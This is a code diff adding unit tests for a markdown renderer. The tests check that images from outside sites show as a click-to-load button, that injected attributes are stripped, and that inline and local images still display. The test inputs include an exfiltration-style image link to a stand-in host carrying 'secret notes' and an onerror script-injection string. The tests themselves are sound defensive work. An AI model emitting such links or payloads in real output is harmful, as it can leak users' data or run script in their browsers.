@@ -60,3 +60,27 @@ describe("lists", () => {
     expect(renderMarkdown("- a\n## Next")).toBe("<ul><li>a</li></ul><h2>Next</h2>");
   });
 });
+
+describe("pictures from the web", () => {
+  it("show as a button naming the site, never as a picture that loads by itself", () => {
+    const html = renderMarkdown("Here: ![chart](https://leak.example/p.png?d=secret%20notes)");
+    expect(html).not.toContain("<img");
+    expect(html).toContain('data-remote-img="https://leak.example/p.png?d=secret%20notes"');
+    expect(html).toContain("Load image from leak.example");
+  });
+
+  it("can't break out of the button's attributes", () => {
+    const html = renderMarkdown('![x" onerror="alert(1)](https://e.example/a.png"onerror="alert(1))');
+    expect(html).not.toContain("<img");
+    expect(html).not.toMatch(/\sonerror="/);
+  });
+
+  it("still show pictures that need no outside site", () => {
+    expect(renderMarkdown("![dot](data:image/png;base64,iVBORw0KGgo=)")).toContain('<img src="data:image/png;base64,iVBORw0KGgo="');
+    expect(renderMarkdown("![mine](brewimg:abc-123)")).toContain('<img data-brewimg="abc-123"');
+  });
+
+  it("leave ordinary links as links", () => {
+    expect(renderMarkdown("[site](https://e.example/x)")).toContain('<a href="https://e.example/x"');
+  });
+});
